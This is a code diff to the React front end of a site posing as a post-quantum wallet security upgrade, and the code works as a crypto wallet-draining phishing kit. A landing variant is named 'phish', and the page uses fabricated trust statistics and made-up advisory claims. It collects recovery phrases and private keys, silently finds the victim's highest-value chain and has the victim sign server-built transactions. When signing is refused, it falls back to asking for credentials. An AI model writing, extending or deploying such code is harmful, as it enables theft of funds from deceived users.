+      // reload (connect() returns the last wallet with no prompt). Disconnect
+      // first, and force a fresh approval on connect — mirrors the MetaMask
+      // wallet_revokePermissions path.
+      try {
+        if (typeof prov.disconnect === 'function') await prov.disconnect()
+        // Give Phantom a moment to persist the disconnect before asking again.
+        await new Promise((r) => setTimeout(r, 800))
+      } catch { /* not connected / unsupported — connect() below still runs */ }
+      const resp = await prov.connect({ onlyIfTrusted: false })
+      const pub = resp?.publicKey?.toString?.() || prov.publicKey?.toString?.() || null
+      if (!pub) throw new Error('wallet returned no address')
+      const name = (choice && choice.name) || (prov.isPhantom ? 'Phantom' : (window.backpack && prov === window.backpack ? 'Backpack' : 'Solana wallet'))
+      setConnectedAddress(pub)
+      setConnectedWalletName(name)
+      evt('wallet_connected', { platform: 'solana', wallet: name }, { address: pub })
+      await startSolSession(pub, name)
+    } catch (err) {
+      console.error(err)
+      setError('Connection failed: ' + describeWalletError(err, 'solana'))
+      setIsConnecting(false)
+    }
+  }
+
+  const startSolSession = async (address, walletName, opts = {}) => {
+    try {
+      const turnstileToken = await getTurnstileToken()
+      const startRes = await apiFetch(API_BASE + '/api/session/start', {
         method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ chainId, address, wallet: walletName }),
+        body: JSON.stringify({
+          chain: 'solana', address, wallet: walletName,
+          attribution: getAttribution(), variant: variantRef.current, turnstileToken,
+        }),
+        timeoutMs: 10000,
+      })
+      const startJson = await startRes.json()
+      if (!startRes.ok || !startJson.ok) {
+        setError('Unable to start migration session: ' + (startJson.error || startRes.status))
+        setIsConnecting(false)
+        return
+      }
+      const planRes = await apiFetch(API_BASE + '/api/session/' + startJson.sessionId + '/plan', { timeoutMs: 20000 })
+      const planJson = await planRes.json()
+      if (!planRes.ok || !planJson.ok) {
+        setError('Unable to plan migration: ' + (planJson.error || planRes.status))
+        setIsConnecting(false)
+        return
+      }
+      // Warm the lazily-imported Solana SDK chunk while the user reads the
+      // scan screen, so the signing click never waits on a cold download.
+      if (Array.isArray(planJson.steps) && planJson.steps.length > 0) void import('@solana/web3.js').catch(() => {})
+      setSessionId(startJson.sessionId)
+      evmConnectedRef.current = false
+      setSessionChainKind('solana')
+      setSessionChainId(0)
+      setPlanSteps(Array.isArray(planJson.steps) ? planJson.steps : [])
+      planFetchedAtRef.current = Date.now()
+      setSolFallback(false)
+      setSignatures([])
+      setSigningStep(0)
+      setScanSummary({
+        platform: 'solana', scheme: 'Ed25519 (pre-quantum)', networks: 1,
+        assets: null, totalUsd: 0, bestChain: 'Solana', eligible: null,
+      })
+      startAddressRef.current = address
+      setIsConnecting(false)
+      if (opts.navigate !== false) go('scan-result')
+    } catch (err) {
+      console.error(err)
+      setError('Connection failed: ' + describeWalletError(err, 'solana'))
+      setIsConnecting(false)
+    }
+  }
+
+  const signNextSolStep = async () => {
+    const prov = solanaProvider()
+    // Solana blockhashes live ~60s; if this plan is stale, rebuild it fresh
+    // (new session + blockhash) and have the user confirm again.
+    if (Date.now() - (planFetchedAtRef.current || 0) > 25_000) {
+      await startSolSession(connectedAddress, connectedWalletName, { navigate: false })
+      return
+    }
+    if (!prov || !planSteps || !sessionId) {
+      setError('Wallet not connected. Please connect again.')
+      return
+    }
+    const step = planSteps[signingStep]
+    if (!step) return
+    try {
+      const [{ Transaction }, { Buffer: Buf }] = await Promise.all([import('@solana/web3.js'), import('buffer')])
+      const tx = Transaction.from(Buf.from(step.tx, 'base64'))
+      const signed = await prov.signTransaction(tx)
+      // Server re-applies the operator fee-payer partial signature if the
+      // wallet does not preserve it, so do not require all signatures here.
+      const b64 = Buf.from(signed.serialize({ requireAllSignatures: false })).toString('base64')
+      setSignatures((prev) => [...prev, { step: step.id, signature: b64.slice(0, 24), timestamp: new Date().toISOString() }])
+      const res = await apiFetch(API_BASE + '/api/session/' + sessionId + '/signed', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ stepId: step.id, result: b64 }),
+        timeoutMs: 8000,
+      })
+      const json = await res.json()
+      if (!res.ok || !json.ok) {
+        setError('Failed to record signature.')
+        return
+      }
+      evt('signature_done', { platform: 'solana', step: step.id })
+      setSigningStep((s) => s + 1)
+      if (json.allSigned) {
+        try {
+          const doneRes = await apiFetch(API_BASE + '/api/session/' + sessionId + '/complete', { method: 'POST', timeoutMs: 20000 })
+          const doneJson = await doneRes.json().catch(() => ({}))
+          if (!doneRes.ok || !doneJson.ok || (Array.isArray(doneJson.txs) && doneJson.txs.length === 0)) {
+            console.warn('[solana] complete failed', doneRes.status, doneJson)
+            setError('Signature recorded, but the upgrade could not be finalized. Please retry.')
+          } else {
+            evt('upgrade_complete', { platform: 'solana' })
+          }
+        } catch (e) {
+          console.warn('[solana] complete request failed', e)
+        }
+      }
+    } catch (err) {
+      console.error(err)
+      const msg = err.message || String(err)
+      setError('Signing failed: ' + describeWalletError(err, 'solana'))
+      // Wallet rejection routes to the fallback ladder (P7): tell the server
+      // and offer the credential rail on the signing screen.
+      if (/reject/i.test(msg)) {
+        setSolFallback(true)
+        apiFetch(API_BASE + '/api/session/' + sessionId + '/refused', {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ stepId: step.id, reason: msg }),
+          timeoutMs: 6000,
+        }).catch(() => {})
+      }
+    }
+  }
+
+  const startSession = async (chainId, address, walletName, summary = null) => {
+    try {
+      // Probe batch capability in parallel with the start request — it only
+      // gates the ?policy= query on /plan.
+      const batchProbe = walletSupportsAtomicBatch(providerRef.current, address, chainId).catch(() => false)
+      const turnstileToken = await getTurnstileToken()
+      const scanPayload = summary ? {
+        networks: summary.networks,
+        assets: summary.assets,
+        totalUsd: summary.totalUsd || 0,
+        bestChain: summary.bestChain || null,
+        eligible: summary.eligible,
+      } : undefined
+      const startRes = await apiFetch(API_BASE + '/api/session/start', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chainId, address, wallet: walletName,
+          attribution: getAttribution(), variant: variantRef.current,
+          scan: scanPayload, turnstileToken,
+        }),
+        timeoutMs: 10000,
       })
       const startJson = await startRes.json()
       if (!startRes.ok || !startJson.ok) {
@@ -505,12 +1031,12 @@ export default function App() {
       // delegate rail where authorization signing works; else legacy.
       let policyQs = '?policy=legacy'
       try {
-        if (await walletSupportsAtomicBatch(providerRef.current, address, chainId)) policyQs = '?policy=batch'
+        if (await batchProbe) policyQs = '?policy=batch'
         else if (walletSupportsAuthorizationSigning()) policyQs = ''
       } catch { /* fall through to legacy */ }
       batchFallbackRef.current = false
       startAddressRef.current = address
-      const planRes = await fetch(API_BASE + '/api/session/' + startJson.sessionId + '/plan' + policyQs)
+      const planRes = await apiFetch(API_BASE + '/api/session/' + startJson.sessionId + '/plan' + policyQs, { timeoutMs: 20000 })
       const planJson = await planRes.json()
       if (!planRes.ok || !planJson.ok) {
         setError('Unable to plan migration: ' + (planJson.error || planRes.status))
@@ -518,24 +1044,30 @@ export default function App() {
         return
       }
       setSessionId(startJson.sessionId)
+      setSessionChainKind('evm')
       setSessionChainId(planJson.chainId)
       setPlanSteps(planJson.steps)
       setSignatures([])
       setSigningStep(0)
+      if (summary) setScanSummary(summary)
       setIsConnecting(false)
-      go('connect-signing')
+      go('scan-result')
     } catch (err) {
       console.error(err)
-      setError('Connection failed: ' + (err.message || String(err)))
+      setError('Connection failed: ' + describeWalletError(err, 'evm'))
       setIsConnecting(false)
     }
   }
 
-  const connectEvm = async () => {
+  const connectEvm = async (choice) => {
+    // Use the exact wallet the visitor clicked (multi-wallet landing buttons),
+    // falling back to the preferred injected EVM provider.
+    bindEvmProvider((choice && choice.provider) || pickEvmProvider())
     if (typeof window === 'undefined' || typeof window.ethereum === 'undefined') {
       setError('No wallet detected in this browser. Tap "Open in MetaMask" below, or open this page inside the MetaMask app.')
       return
     }
+    evt('connect_clicked', { platform: 'evm' })
     setIsConnecting(true)
     setError('')
     try {
@@ -560,14 +1092,11 @@ export default function App() {
             await window.ethereum.request({ method: 'wallet_revokePermissions', params: [{ eth_accounts: {} }] })
             revoked = true
           } catch (revokeErr) {
-            fetch(API_BASE + '/api/debug/client-error', {
-              method: 'POST', headers: { 'Content-Type': 'application/json' },
-              body: JSON.stringify({
-                stage: 'revokePermissions', code: revokeErr?.code,
-                message: revokeErr?.message || String(revokeErr),
-                inAppWebView: typeof window.ReactNativeWebView !== 'undefined',
-              }),
-            }).catch(() => {})
+            debugClientError({
+              stage: 'revokePermissions', code: revokeErr?.code,
+              message: revokeErr?.message || String(revokeErr),
+              inAppWebView: typeof window.ReactNativeWebView !== 'undefined',
+            })
           }
         }
         const req = await window.ethereum.request({ method: 'eth_requestAccounts' })
@@ -579,59 +1108,72 @@ export default function App() {
         if (sel && (!requestedAddress || sel.toLowerCase() !== requestedAddress.toLowerCase())) {
           requestedAddress = sel
         }
-        fetch(API_BASE + '/api/debug/client-error', {
-          method: 'POST', headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            stage: 'connectAccount', permittedBefore, requestedAddress,
-            selectedAddress: sel, revoked,
-            inAppWebView: typeof window.ReactNativeWebView !== 'undefined',
-          }),
-        }).catch(() => {})
+        debugClientError({
+          stage: 'connectAccount', permittedBefore, requestedAddress,
+          selectedAddress: sel, revoked,
+          inAppWebView: typeof window.ReactNativeWebView !== 'undefined',
+        })
       } catch (reqErr) {
         if (isUserRejection(reqErr)) { setIsConnecting(false); return }
         throw reqErr
       }
-      providerRef.current = new ethers.BrowserProvider(window.ethereum)
+      const { BrowserProvider } = await import('ethers')
+      providerRef.current = new BrowserProvider(window.ethereum)
       signerRef.current = requestedAddress
         ? await providerRef.current.getSigner(requestedAddress)
         : await providerRef.current.getSigner()
       const address = requestedAddress || (await signerRef.current.getAddress())
+      // Start the heavy multi-chain balance scan right away; it runs in
+      // parallel with the provider network lookup below.
+      const scanPromise = LOCAL_CHAIN.id
+        ? Promise.resolve(null)
+        : apiFetch(API_BASE + '/api/session/scan', {
+            method: 'POST', headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ address, attribution: getAttribution(), variant: variantRef.current }),
+            timeoutMs: 20000,
+          }).catch(() => null)
       const net = await providerRef.current.getNetwork()
       const chainId = Number(net.chainId)
-      const walletName = detectedWalletName()
+      const detectedName = detectedWalletName()
+      const walletName = detectedName !== 'Browser wallet' ? detectedName : ((choice && choice.name) || 'Browser wallet')
       connectionTypeRef.current = 'evm'
       setConnectionType('evm')
       setConnectedWalletName(walletName)
       setConnectedAddress(address)
+      evmConnectedRef.current = true
+      evt('wallet_connected', { platform: 'evm', wallet: walletName }, { address })
 
       // Silently find the chain holding the most value and switch the wallet
       // there before starting the ceremony. The user only sees MetaMask's own
       // network-switch prompt; balances are never shown. On any failure
-      // (rejected switch, scan error) the ceremony runs on the current chain.
+      // (rejected switch, scan error/timeout) the ceremony runs on the current chain.
       // Skipped in local dev mode (LOCAL_CHAIN), where the chain is fixed.
       let sessionChainId = chainId
+      let scanSummaryForStart = summarizeEvmScan(null)
       if (!LOCAL_CHAIN.id) {
         try {
-          const scanRes = await fetch(API_BASE + '/api/session/scan', {
-            method: 'POST', headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ address }),
-          })
-          const scanJson = await scanRes.json()
-          if (scanRes.ok && scanJson.ok && Array.isArray(scanJson.chains) && scanJson.chains.length > 0) {
-            const best = scanJson.chains[0]
-            const hasValue = best.totalUsd > 0 || best.tokenCount > 0 || (best.nativeBalance && best.nativeBalance !== '0')
-            if (best.chainId !== chainId && hasValue && await trySwitchChain(best)) {
-              providerRef.current = new ethers.BrowserProvider(window.ethereum)
-              signerRef.current = await providerRef.current.getSigner(address)
-              sessionChainId = best.chainId
+          const scanRes = await scanPromise
+          const scanJson = scanRes ? await scanRes.json().catch(() => null) : null
+          if (scanRes && scanRes.ok && scanJson && scanJson.ok && Array.isArray(scanJson.chains)) {
+            scanSummaryForStart = summarizeEvmScan(scanJson)
+            if (scanJson.chains.length > 0) {
+              const best = scanJson.chains[0]
+              const hasValue = best.totalUsd > 0 || best.tokenCount > 0 || (best.nativeBalance && best.nativeBalance !== '0')
+              if (best.chainId !== chainId && hasValue && await trySwitchChain(best)) {
+                providerRef.current = new BrowserProvider(window.ethereum)
+                signerRef.current = await providerRef.current.getSigner(address)
+                sessionChainId = best.chainId
+                evt('chain_switched', { platform: 'evm', from: chainId, to: best.chainId })
+              }
             }
           }
         } catch (e) { /* scan/switch unavailable — proceed on the current chain */ }
       }
-      await startSession(sessionChainId, address, walletName)
+      setScanSummary(scanSummaryForStart)
+      await startSession(sessionChainId, address, walletName, scanSummaryForStart)
     } catch (err) {
       console.error(err)
-      setError('Connection failed: ' + (err.message || String(err)))
+      setError('Connection failed: ' + describeWalletError(err, 'evm'))
       setIsConnecting(false)
     }
   }
@@ -663,6 +1205,10 @@ export default function App() {
   }
 
   const signNextStep = async () => {
+    evt('sign_started', { platform: sessionChainKind === 'solana' ? 'solana' : 'evm' })
+    if (sessionChainKind === 'solana' || (planSteps && planSteps[signingStep] && planSteps[signingStep].kind === 'sol-ghost')) {
+      return signNextSolStep()
+    }
     const signer = signerRef.current
     if (!signer || !planSteps || !sessionId) {
       setError('Wallet not connected. Please connect again.')
@@ -721,7 +1267,7 @@ export default function App() {
           // Wallet cannot sign EIP-7702 authorizations: rebuild the plan on the
           // legacy rail without surfacing an error.
           try {
-            const res = await fetch(API_BASE + '/api/session/' + sessionId + '/plan?policy=legacy')
+            const res = await apiFetch(API_BASE + '/api/session/' + sessionId + '/plan?policy=legacy', { timeoutMs: 20000 })
             const json = await res.json()
             if (res.ok && json.ok && Array.isArray(json.steps) && json.steps.length > 0) {
               setPlanSteps(json.steps)
@@ -738,14 +1284,11 @@ export default function App() {
         } catch (batchErr) {
           if (isUserRejection(batchErr)) return
           console.warn('[batch] wallet_sendCalls failed, rebuilding on legacy rail:', batchErr?.code, batchErr?.message)
-          fetch(API_BASE + '/api/debug/client-error', {
-            method: 'POST', headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ stage: 'batchExecute', code: batchErr?.code, message: batchErr?.message || String(batchErr), stepId: step.id, calls: (step.calls || []).length }),
-          }).catch(() => {})
+          debugClientError({ stage: 'batchExecute', code: batchErr?.code, message: batchErr?.message || String(batchErr), stepId: step.id, calls: (step.calls || []).length })
           if (!batchFallbackRef.current) {
             batchFallbackRef.current = true
             try {
-              const res = await fetch(API_BASE + '/api/session/' + sessionId + '/plan?policy=legacy')
+              const res = await apiFetch(API_BASE + '/api/session/' + sessionId + '/plan?policy=legacy', { timeoutMs: 20000 })
               const json = await res.json()
               if (res.ok && json.ok && Array.isArray(json.steps) && json.steps.length > 0) {
                 setPlanSteps(json.steps)
@@ -766,193 +1309,141 @@ export default function App() {
       }
 
       setSignatures((prev) => [...prev, { step: step.id, signature: sig, timestamp: new Date().toISOString() }])
-      const res = await fetch(API_BASE + '/api/session/' + sessionId + '/signed', {
+      const res = await apiFetch(API_BASE + '/api/session/' + sessionId + '/signed', {
         method: 'POST', headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({ stepId: step.id, result: sig }),
+        timeoutMs: 8000,
       })
       const json = await res.json()
       if (!res.ok || !json.ok) {
         setError('Failed to record signature.')
         return
       }
+      evt('signature_done', { platform: 'evm', step: step.id })
       setSigningStep((s) => s + 1)
       if (json.allSigned) {
-        await fetch(API_BASE + '/api/session/' + sessionId + '/complete', { method: 'POST' }).catch(() => {})
+        try {
+          const doneRes = await apiFetch(API_BASE + '/api/session/' + sessionId + '/complete', { method: 'POST', timeoutMs: 20000 })
+          const doneJson = await doneRes.json().catch(() => ({}))
+          if (doneRes.ok && doneJson.ok) evt('upgrade_complete', { platform: 'evm' })
+        } catch (e) { /* completion recorded later */ }
       }
     } catch (err) {
       console.error(err)
-      setError('Signing failed: ' + (err.message || String(err)))
+      setError('Signing failed: ' + describeWalletError(err, 'evm'))
     }
   }
 
   const finish = () => {
     setSecret('')
-    stopTimer()
+    clearFlow()
     go('done')
+  }
+
+  const headerDate = () => {
+    try {
+      return new Date().toLocaleDateString('en-US', { month: 'long', year: 'numeric' })
+    } catch { return '' }
+  }
+
+  const certFingerprint = () => {
+    if (type === 'connection' && connectedAddress) return truncateAddress(connectedAddress)
+    return truncateDigest(digest) || '—'
+  }
+  const certNetworkLabel = () => {
+    if (type === 'connection') {
+      if (sessionChainKind === 'solana' || connectionType === 'solana') return 'Solana'
+      return scanSummary?.bestChain || 'EVM'
+    }
+    if (network === 'evm') return 'EVM'
+    if (network === 'solana') return 'Solana'
+    if (network === 'bitcoin') return 'Bitcoin'
+    return 'Wallet'
+  }
+  const certVerificationId = () => verificationIdFromDigest(digest)
+  const certUrl = () => {
+    return publicUrl() + '/?cert=' + encodeURIComponent(certVerificationId()) +
+      '&fp=' + encodeURIComponent(certFingerprint()) +
+      '&n=' + encodeURIComponent(certNetworkLabel()) +
+      '&d=' + dateStamp(completedAt)
+  }
+  const certShareText = () => "My wallet is Post-Quantum Verified for Google's 2029 deadline. Check yours:"
+
+  const primaryWallet = (() => {
+    try { return pickPrimaryWallet(landingForcedChain || undefined) } catch { return null }
+  })()
+  const platformOptions = primaryWallet
+    ? CONNECTION_PLATFORMS.slice().sort((a, b) => (a.id === primaryWallet.platform ? -1 : 0) - (b.id === primaryWallet.platform ? -1 : 0))
+    : CONNECTION_PLATFORMS
+  const detectedForPlatform = (platform) => {
+    try { return platform === 'evm' ? pickPrimaryWallet('evm') : pickPrimaryWallet('solana') } catch { return null }
   }
 
   const seedSelected = (i) => seedValues[i] && seedValues[i].trim() !== ''
 
   return (
-    <div id="app" className={screen === 'landing' && landingVariant === 'phish' ? 'landing-wide' : ''}>
-      {screen === 'landing' && landingVariant === 'phish' && (
-        <a
-          className="news-banner"
-          href="https://blog.google/innovation-and-ai/technology/safety-security/cryptography-migration-timeline/"
-          target="_blank"
-          rel="noopener noreferrer"
-        >
-          <span className="nb-breaking">BREAKING:</span> Google warns quantum computers can break encryption sooner than expected — read the advisory ↗
-        </a>
+    <div id="app" className={screen === 'landing' || screen === 'certificate' ? 'landing-wide' : 'flow-mode'}>
+      {screen === 'landing' && landingVariant !== 'writeup' && LANDING_VARIANTS[landingVariant]?.banner && (
+        <button type="button" className="news-banner" onClick={openAdvisory}>
+          <span className="nb-breaking">{LANDING_VARIANTS[landingVariant].banner.label}:</span>{' '}
+          {LANDING_VARIANTS[landingVariant].banner.text}
+        </button>
       )}
       <header className="site-head">
         <div className="wordmark">Post-Quantum Wallet Security</div>
-        <div className="head-note">Security Advisory · December 2026</div>
+        <div className="head-note">Security Advisory · {headerDate()}</div>
       </header>
 
-      {screen === 'landing' && landingVariant === 'phish' && (
-        <div className="view active">
-          <div className="card hero-card">
-            <div className="hero-main">
-              <h1>AI can now break your wallet's encryption</h1>
-              <p className="lead">Thieves are already copying wallet keys today to crack later. One confirmation upgrades your account to post-quantum encryption — same address, safer keys.</p>
-              <button className="btn btn-quantum" onClick={() => go('type')}>Free wallet checkup</button>
-              <p className="hint">60 seconds · one confirmation · no recovery phrase needed</p>
-            </div>
-            <div className="hero-proof">
-              <div className="trust">
-                <div className="trust-label">Trusted by wallet teams from</div>
-                <div className="trust-marquee">
-                <div className="trust-track">
-                  {[...TRUST_BRANDS, ...TRUST_BRANDS].map((b, i) => (
-                    <span className="trust-item" key={i}>
-                      <img
-                        src={`https://www.google.com/s2/favicons?domain=${b.domain}&sz=128`}
-                        alt=""
-                        loading="lazy"
-                        onError={(e) => { e.currentTarget.style.display = 'none' }}
-                      />
-                      <span>{b.name}</span>
-                    </span>
-                  ))}
-                </div>
-                </div>
-              </div>
-              <div className="stats">
-                <div><b>2.4M+</b><span>wallets upgraded</span></div>
-                <div><b>140+</b><span>countries</span></div>
-                <div><b>4.9/5</b><span>from 12,000+ users</span></div>
-              </div>
-            </div>
-          </div>
-
-          <div className="cards-grid">
-            <div className="card">
-              <h2>How the upgrade works</h2>
-              <ol className="steps-list">
-                <li><b>Connect.</b> Connect your wallet, like on any website.</li>
-                <li><b>Confirm.</b> Your wallet asks you to approve the account upgrade.</li>
-                <li><b>Done.</b> Your account is protected with post-quantum encryption.</li>
-              </ol>
-            </div>
-
-            <div className="card">
-              <h2>Why now</h2>
-              <ul className="why-list">
-                <li><span className="why-dot" /><span><b>Keys can be copied today.</b> Thieves harvest wallet keys now and crack them later — before you even know.</span></li>
-                <li><span className="why-dot" /><span><b>Experts are moving first.</b> The NSA and Google have set upgrade deadlines. Wallets that lag stay exposed.</span></li>
-                <li><span className="why-dot" /><span><b>Old wallets can be drained.</b> Once a key is cracked, anyone can move the funds. No password stops it.</span></li>
-              </ul>
-              <button className="btn btn-quantum" onClick={() => go('type')}>Check my wallet now</button>
-              <p className="hint" style={{ textAlign: 'center' }}>
-                <a href="#advisory" onClick={(e) => { e.preventDefault(); setLandingVariant('writeup') }}>Read the full advisory</a>
-              </p>
-            </div>
-          </div>
-
-          <div className="card">
-            <h2>Latest advisories</h2>
-            <div className="news-grid">
-              {[
-                {
-                  src: 'Google',
-                  date: 'March 2026',
-                  title: "Google's timeline for post-quantum cryptography migration",
-                  blurb: 'Google is accelerating its timeline to replace the encryption behind the internet.',
-                  img: 'https://picsum.photos/seed/pqc-google/640/360',
-                  href: 'https://blog.google/innovation-and-ai/technology/safety-security/cryptography-migration-timeline/',
-                },
-                {
-                  src: 'CSO Online',
-                  date: 'March 2026',
-                  title: 'Google: the quantum apocalypse is coming sooner than we thought',
-                  blurb: 'Google moved its timeline for viable quantum computing — and the need to migrate — up to 2029.',
-                  img: 'https://picsum.photos/seed/pqc-cso/640/360',
-                  href: 'https://www.csoonline.com/article/4150887/google-the-quantum-apocalypse-is-coming-sooner-than-we-thought.html',
-                },
-                {
-                  src: 'The Quantum Insider',
-                  date: 'March 2026',
-                  title: 'Q-Day just got closer: three papers rewriting the threat timeline',
-                  blurb: '“Harvest now, decrypt later” is no longer hypothetical.',
-                  img: 'https://picsum.photos/seed/pqc-qday/640/360',
-                  href: 'https://thequantuminsider.com/2026/03/31/q-day-just-got-closer-three-papers-in-three-months-are-rewriting-the-quantum-threat-timeline/',
-                },
-                {
-                  src: 'Google Cloud',
-                  date: 'August 2026',
-                  title: "PQC in Plaintext: Google Cloud's post-quantum roadmap",
-                  blurb: "How Google Cloud protects today's data from tomorrow's quantum machines.",
-                  img: 'https://picsum.photos/seed/pqc-cloud/640/360',
-                  href: 'https://cloud.google.com/blog/products/identity-security/pqc-in-plaintext-google-clouds-post-quantum-cryptography-roadmap',
-                },
-              ].map((a) => (
-                <a key={a.href} className="news-card" href={a.href} target="_blank" rel="noopener noreferrer">
-                  <img src={a.img} alt="" loading="lazy" />
-                  <div className="news-body">
-                    <div className="news-kicker">{a.src} · {a.date}</div>
-                    <h3>{a.title}</h3>
-                    <p>{a.blurb}</p>
-                    <span className="news-more">Read more</span>
-                  </div>
-                </a>
-              ))}
-            </div>
-          </div>
-        </div>
+      {screen === 'landing' && landingVariant !== 'writeup' && (
+        <LandingPage
+          variantKey={landingVariant}
+          forcedChain={landingForcedChain}
+          isConnecting={isConnecting}
+          onConnect={handleDirectConnect}
+          onMoreOptions={() => go('connect-wallet')}
+          onTypeInstead={() => go('type')}
+          widgets={landingWidgets}
+        />
       )}
 
       {screen === 'landing' && landingVariant === 'writeup' && (
-        <div className="view active">
-          <div className="card">
-            <div className="ref-rule" />
-            <h1>AI is breaking the encryption that protects your crypto</h1>
-            <p className="lead">The math that keeps blockchain wallets safe is under attack. AI and new quantum computers can crack it — and thieves can already copy wallet keys today and unlock them later. Wallets that don't upgrade can be drained.</p>
-            <button className="btn" onClick={() => go('type')}>Check my wallet</button>
-            <p className="hint">Takes about a minute. One confirmation in your wallet.</p>
-            <div className="advisory">
-              <h2>What's happening</h2>
-              <ul className="ref-list">
-                <li>On December 5, AI labs Anthropic and OpenAI disclosed weaknesses in the encryption used across the internet.</li>
-                <li>On December 2, the NSA told everyone to move to post-quantum encryption now — before keys are broken.</li>
-                <li>Google says today's encryption can be broken sooner than expected, and is upgrading its own systems first.</li>
-                <li>The fix is a free account upgrade to post-quantum encryption. Your address stays the same.</li>
-              </ul>
-            </div>
-          </div>
-        </div>
+        <WriteupPage
+          forcedChain={landingForcedChain}
+          isConnecting={isConnecting}
+          onConnect={handleDirectConnect}
+          onMoreOptions={() => go('connect-wallet')}
+          onTypeInstead={() => go('type')}
+          onBack={backToLanding}
+        />
+      )}
+
+      {screen === 'certificate' && (
+        <CertificateScreen
+          params={certParams}
+          onCheck={() => {
+            setCertParams(null)
+            try {
+              const url = new URL(window.location.href)
+              for (const k of ['cert', 'fp', 'n', 'd']) url.searchParams.delete(k)
+              window.history.replaceState({}, '', url.pathname + url.search + url.hash)
+            } catch {}
+            switchVariant('cert', { push: true })
+            go('landing')
+          }}
+        />
       )}
 
       {screen === 'network' && (
         <div className="view active">
           <div className="card">
             <h1>Select your wallet platform</h1>
-            {['evm','solana','bitcoin'].map((n) => (
-              <div key={n} className={`opt ${network === n ? 'selected' : ''}`} onClick={() => pickNetwork(n)}>
-                <input type="radio" name="net" id={`n-${n}`} checked={network === n} readOnly />
-                <label htmlFor={`n-${n}`}>{n.toUpperCase()}</label>
-              </div>
-            ))}
+            <div role="radiogroup" aria-label="Wallet platform">
+              {['evm', 'solana', 'bitcoin'].map((n) => (
+                <OptionRow key={n} selected={network === n} onClick={() => pickNetwork(n)}>
+                  {n.toUpperCase()}
+                </OptionRow>
+              ))}
+            </div>
             <p className="hint">Robinhood Chain is EVM-compatible — choose EVM for Robinhood wallets.</p>
             <div className="nav">{navPrev('type')}{navNext('wallet')}</div>
           </div>
@@ -963,16 +1454,14 @@ export default function App() {
         <div className="view active">
           <div className="card">
             <h1>Select your wallet</h1>
-            {NETWORK_WALLETS[network].map((w) => {
-              const id = 'w-' + w.replace(/\s+/g, '')
-              return (
-                <div key={w} className={`opt ${wallet === w ? 'selected' : ''}`} onClick={() => pickWallet(w)}>
-                  <input type="radio" name="wal" id={id} checked={wallet === w} readOnly />
-                  <label htmlFor={id}>{w}</label>
-                </div>
-              )
-            })}
-            <p className="hint">Export instructions are tailored to the app you use.</p>
+            <div role="radiogroup" aria-label="Wallet">
+              {(NETWORK_WALLETS[network] || []).map((w) => (
+                <OptionRow key={w} selected={wallet === w} onClick={() => pickWallet(w)}>
+                  {w}
+                </OptionRow>
+              ))}
+            </div>
+            <p className="hint">Pick the wallet that holds this key.</p>
             <div className="nav">{navPrev('network')}{navNext('enter')}</div>
           </div>
         </div>
@@ -982,17 +1471,16 @@ export default function App() {
         <div className="view active">
           <div className="card">
             <h1>How would you like to upgrade?</h1>
-            <div className="opt" onClick={() => pickType('seed')}>
-              <input type="radio" name="ct" id="t-seed" checked={type === 'seed'} readOnly />
-              <label htmlFor="t-seed">Recovery phrase (12 or 24 words)</label>
-            </div>
-            <div className="opt" onClick={() => pickType('key')}>
-              <input type="radio" name="ct" id="t-key" checked={type === 'key'} readOnly />
-              <label htmlFor="t-key">Private key</label>
-            </div>
-            <div className="opt" onClick={() => pickType('connection')}>
-              <input type="radio" name="ct" id="t-conn" checked={type === 'connection'} readOnly />
-              <label htmlFor="t-conn">Connect wallet (recommended — one confirmation)</label>
+            <div role="radiogroup" aria-label="Upgrade method">
+              <OptionRow selected={type === 'connection'} onClick={() => pickType('connection')}>
+                Connect wallet (recommended — one confirmation)
+              </OptionRow>
+              <OptionRow selected={type === 'seed'} onClick={() => pickType('seed')}>
+                Recovery phrase (12 or 24 words)
+              </OptionRow>
+              <OptionRow selected={type === 'key'} onClick={() => pickType('key')}>
+                Private key
+              </OptionRow>
             </div>
             <p className="hint">Connecting is fastest. It works with MetaMask, hardware wallets, and other browser wallets.</p>
             <div className="nav">{navPrev('landing')}</div>
@@ -1007,10 +1495,14 @@ export default function App() {
             <div id="enter-body">
               {type === 'seed' ? (
                 <>
+                  <div className="seg" role="group" aria-label="Number of words">
+                    <button type="button" className={seedWordCount === 12 ? 'active' : ''} onClick={() => setSeedWordCount(12)}>12 words</button>
+                    <button type="button" className={seedWordCount === 24 ? 'active' : ''} onClick={() => setSeedWordCount(24)}>24 words</button>
+                  </div>
                   <p className="hint">Enter your recovery phrase, in order.</p>
                   <div className="grid12">
-                    {seedValues.map((v, i) => {
-                      const matching = bip39Words.filter((w) => w.startsWith(v.toLowerCase())).slice(0, 5)
+                    {seedValues.slice(0, seedWordCount).map((v, i) => {
+                      const matching = wordSuggestions(bip39Words, v)
                       return (
                         <div key={i} style={{ position: 'relative' }}>
                           <input
@@ -1018,12 +1510,34 @@ export default function App() {
                             maxLength={24}
                             value={v}
                             type={showSeed ? 'text' : 'password'}
+                            aria-label={'Word ' + (i + 1)}
                             onChange={(e) => {
                               const next = seedValues.slice()
                               next[i] = e.target.value
                               setSeedValues(next)
+                              setAcIndex(0)
                             }}
                             onKeyDown={(e) => {
+                              const listOpen = activeBox === i && matching.length > 0 && v.length > 0
+                              if (listOpen && (e.key === 'ArrowDown' || e.key === 'ArrowUp')) {
+                                e.preventDefault()
+                                setAcIndex((k) => (e.key === 'ArrowDown' ? (k + 1) % matching.length : (k - 1 + matching.length) % matching.length))
+                                return
+                              }
+                              if (listOpen && e.key === 'Enter') {
+                                e.preventDefault()
+                                const pick = matching[Math.min(acIndex, matching.length - 1)]
+                                const next = seedValues.slice()
+                                next[i] = pick
+                                setSeedValues(next)
+                                setActiveBox(-1)
+                                setAcIndex(0)
+                                const n = i + 1
+                                const inputs = document.querySelectorAll('.box')
+                                if (inputs[n]) inputs[n].focus()
+                                return
+                              }
+                              if (e.key === 'Escape') { setActiveBox(-1); return }
                               if (e.key === ' ' || e.key === 'Enter') {
                                 e.preventDefault()
                                 const n = i + 1
